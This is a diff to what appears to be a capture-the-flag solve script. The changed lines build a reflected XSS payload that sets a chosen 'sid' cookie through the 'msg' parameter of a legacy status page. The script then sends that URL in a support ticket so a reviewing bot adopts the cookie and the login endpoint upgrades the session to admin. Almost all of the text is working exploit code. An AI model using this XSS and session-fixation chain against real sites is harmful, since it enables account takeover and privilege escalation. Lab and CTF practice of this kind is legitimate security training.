@@ -204,10 +204,12 @@ def solve(args):
     if "Token accepted" not in r.text:
         fail(f"support token rejected: {r.status_code}")
 
-    # Same-origin reflected XSS on the legacy status page. The bot will adopt
-    # this sid cookie and the staff login endpoint upgrades it to admin.
+    # Same-origin reflected XSS on the legacy status page, which lives on the
+    # reservation portal. The bot will adopt this sid cookie, and the login
+    # endpoint on the same origin (proxied to the staff app) upgrades the
+    # session to admin.
     payload = "<script>document.cookie='sid=%s;path=/'</script>" % sid
-    ticket_url = "/status/?msg=" + quote(payload, safe="")
+    ticket_url = f"{portal}/status/?msg=" + quote(payload, safe="")
     r = s.post(
         f"{staff}/tickets",
         data={"token": token, "title": "status page", "body": "review", "url": ticket_url},
